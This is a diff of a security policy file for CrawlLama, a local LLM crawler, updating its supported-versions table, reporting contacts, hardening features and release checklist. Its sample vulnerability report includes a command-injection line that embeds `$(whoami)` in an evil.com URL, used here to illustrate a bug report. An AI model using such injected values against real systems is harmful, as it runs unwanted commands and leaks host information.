@@ -1,9 +1,10 @@
-
 # Security Policy
+
+> **Status:** Current | **Version:** v1.4.12 | **Last Updated:** 2026-12-04 | **Last Reviewed:** 2026-12-04
 
 ---
 
- **Navigation:** [README](README.md) | [Contributing](CONTRIBUTING.md) | [Docs](docs/README.md) | [Changelog](CHANGELOG.md)
+**Navigation:** [README](README.md) | [Contributing](CONTRIBUTING.md) | [Docs](docs/README.md) | [Changelog](CHANGELOG.md)
 
 ---
 
@@ -13,15 +14,15 @@ The security of CrawlLama is important to us. If you discover a vulnerability, p
 
 ## Supported Versions
 
-We provide security updates for the following versions: | Version | Supported |
+We provide security updates for the following versions:
 
-| Version   | Supported          |
-|-----------|--------------------|
+| Version    | Supported          |
+|------------|--------------------|
 | **1.4.12** | :white_check_mark: |
-| 1.4.11    | :x:                |
-| 1.3.x     | :x:                |
-| 1.2.x     | :x:                |
-| < 1.2     | :x:                |
+| 1.4.11     | :x:                |
+| 1.3.x      | :x:                |
+| 1.2.x      | :x:                |
+| < 1.2      | :x:                |
 
 ## Reporting Vulnerabilities
 
@@ -41,7 +42,7 @@ Please report vulnerabilities responsibly via:
 
 #### Email (alternative for sensitive leaks)
 
-- **Email**: [arn-c0de@protonmail.com](mailto: arn-c0de@protonmail.com)
+- **Email**: [arn-c0de@protonmail.com](mailto:arn-c0de@protonmail.com)
 - **Subject**: `[SECURITY] Short Description`
 - **Encryption**: Proton Mail offers end-to-end encryption
 
@@ -59,7 +60,7 @@ Please provide as many details as possible:
 
 **Example:**
 
-```markdown
+~~~markdown
 **Vulnerability:** Command Injection in page_reader.py
 
 **Version:** v1.3.0
@@ -83,6 +84,7 @@ fetch_page("http://evil.com$(whoami)")
 
 **Suggestion:**
 URL validation with `validators.url()` before processing
+~~~
 
 ---
 
@@ -97,18 +99,20 @@ We strive for the following response times:
 
 ## Severity Levels
 
-We use the [CVSS v3.1](https://www.first.org/cvss/calculator/3.1) scoring system: | Severity | CVSS Score | Examples |
-|-------------|------------|---------------------------|
-| **Critical**| 9.0-10.0 | RCE, Authentication Bypass|
-| **High** | 7.0-8.9 | SQL Injection, XSS |
-| **Medium** | 4.0-6.9 | CSRF, Information Disclosure|
-| **Low** | 0.1-3.9 | Minor Information Leaks |
+We use the [CVSS v3.1](https://www.first.org/cvss/calculator/3.1) scoring system:
+
+| Severity     | CVSS Score | Examples                     |
+|--------------|------------|------------------------------|
+| **Critical** | 9.0–10.0   | RCE, Authentication Bypass   |
+| **High**     | 7.0–8.9    | SQL Injection, XSS           |
+| **Medium**   | 4.0–6.9    | CSRF, Information Disclosure |
+| **Low**      | 0.1–3.9    | Minor Information Leaks      |
 
 ## Known Security Risks
 
 ### Local Operation Required
 
-CrawlLama is designed for **local operation**. All LLM processing (Ollama) happens locally, ensuring data privacy. However, web searches and data fetching inherently require internet access and are not local operations. For enhanced privacy during these operations, we recommend using a VPN or proxy.
+CrawlLama is designed for **local operation**. All LLM processing (Ollama) happens locally, ensuring data privacy. However, web searches and data fetching inherently require internet access and are not local operations. For enhanced privacy during these operations, you can enable the built-in **[Tor Mode](docs/guides/TOR_MODE.md)** (`TOR_MODE=1`) or use a VPN/proxy.
 
 If exposed publicly (e.g. via FastAPI):
 
@@ -139,8 +143,8 @@ If exposed publicly (e.g. via FastAPI):
 - **Model Hallucination**: Generated misinformation
 
 **Mitigation:**
-- Hallucination detection enabled (`core/hallu_detect.py`)
-- Output sanitization
+- Optional hallucination detection (`core/hallu/`, facade `core/hallu_detect.py`; disabled by default in `config.json.example` for performance)
+- Output sanitization and `[EXTERNAL_WEB_CONTENT_*]` trust markers
 - Source attribution
 
 ### Dependency Vulnerabilities
@@ -185,9 +189,9 @@ POST /csrf-token
 Headers: X-API-Key: your-key
 
 # 2. Use token in subsequent requests
-POST /config
+PATCH /config
 Headers:
- X-API-Key: your-key
+ X-API-Key: your-admin-key
  X-CSRF-Token: token-from-step-1
 ```
 
@@ -212,13 +216,14 @@ validate_url_ssrf_safe() # SSRF protection with DNS rebinding detection
 # Configurable via RATE_LIMIT environment variable
 ```
 
-### 5. Session Management
+### 5. Per-Principal Session Management
 
 ```python
-# Session persistence for the conversation/agent state
-POST /session/save   # Persist current session state
-POST /session/load   # Reload persisted session state
-POST /session/clear  # Reset conversation history
+# Isolated per-principal conversation sessions (api/sessions.py)
+# Clients cannot view or continue another principal's session state
+POST /session/save   # Persist current session state (user role + CSRF)
+POST /session/load   # Reload persisted session state (user role + CSRF)
+POST /session/clear  # Reset conversation history (user role + CSRF)
 ```
 
 ### 6. Audit Logging
@@ -271,12 +276,13 @@ config = SecureConfig()
 config.set_api_key("api_key", "secret", encrypt=True) # Encrypted
 ```
 
-### 10. Plugin Sandbox
+### 10. Plugin Verification & Isolation
 
 ```python
-# Plugins run in a separate namespace
-# No access to sensitive data
-# Path traversal protection
+# Plugins loaded via PluginManager (and POST /plugins/{name}/load) require:
+# - Explicit allowlist entry in config.json (enabled: true)
+# - Matching SHA-256 hash verified on the exact bytes executed
+# - Path traversal validation on plugin names
 ```
 
 ### 11. Security Headers
@@ -314,6 +320,8 @@ Automatic security configuration validation on startup:
  ALLOWED_HOSTS=yourdomain.com,www.yourdomain.com
  ALLOWED_ORIGINS=https://yourdomain.com,https://www.yourdomain.com
  RATE_LIMIT_SECRET=your-secret-for-rate-limiting
+ HMAC_KEY=your-dedicated-hmac-key-for-pii-hashing
+ SECURITY_STRICT_MODE=true
  REDIS_URL=redis://localhost:6379/0 # For distributed deployments
  ```
 4. **Do not expose API**: Local access only recommended, or use reverse proxy with TLS
@@ -352,26 +360,26 @@ Automatic security configuration validation on startup:
 
 ## Security Checklist Before Release
 
-- [] `pip-audit` shows no critical/high vulnerabilities
-- [] No secrets committed in code/config
-- [] `.env.example` contains only placeholders
-- [] Domain blacklist updated
-- [] Rate limiting enabled and tested
-- [] Input validation for all user inputs
-- [] Output sanitization for LLM responses
-- [] CSRF protection applied to state-changing endpoints
-- [] RBAC roles configured and tested
-- [] Audit logging enabled and tested
-- [] API key rotation mechanism tested
-- [] Session management configured (timeouts, IP tracking)
-- [] Security headers validated
-- [] Origin/Referer validation tested
-- [] Startup security validation passes
-- [] Security tests pass (CSRF, RBAC, SSRF, XSS, path traversal)
-- [] Documentation updated (SECURITY.md, API docs)
-- [] Production configuration reviewed (ALLOWED_HOSTS, ALLOWED_ORIGINS)
-- [] Redis configured for distributed deployments
-- [] HTTPS/TLS configured for production
+- [ ] `pip-audit` shows no critical/high vulnerabilities
+- [ ] No secrets committed in code/config (`uv run python scripts/secret_scanner.py`)
+- [ ] `.env.example` contains only placeholders
+- [ ] Domain blacklist updated
+- [ ] Rate limiting enabled and tested (atomic Redis WATCH/MULTI + fallback)
+- [ ] Input validation for all user inputs
+- [ ] Output sanitization for LLM responses
+- [ ] CSRF protection applied to state-changing endpoints
+- [ ] RBAC roles configured and tested (including managed-key principal ownership)
+- [ ] Audit logging enabled and tested (`0o600` across rotations)
+- [ ] API key rotation mechanism tested
+- [ ] Per-principal session isolation verified (`tests/security/test_principal_sessions.py`)
+- [ ] Security headers validated (preserved on `403`/`429`)
+- [ ] Origin/Referer validation tested
+- [ ] Startup security validation passes (`SECURITY_STRICT_MODE=true`)
+- [ ] Security tests pass (`uv run pytest tests/security/ -v`)
+- [ ] Documentation updated (`SECURITY.md`, `docs/security/api-security-guide.md`, `docs/guides/API_USAGE.md`)
+- [ ] Production configuration reviewed (`ALLOWED_HOSTS`, `ALLOWED_ORIGINS`, `HMAC_KEY`, `RATE_LIMIT_SECRET`)
+- [ ] Redis configured for distributed deployments
+- [ ] HTTPS/TLS configured for production
 
 ## Disclosure Policy
 
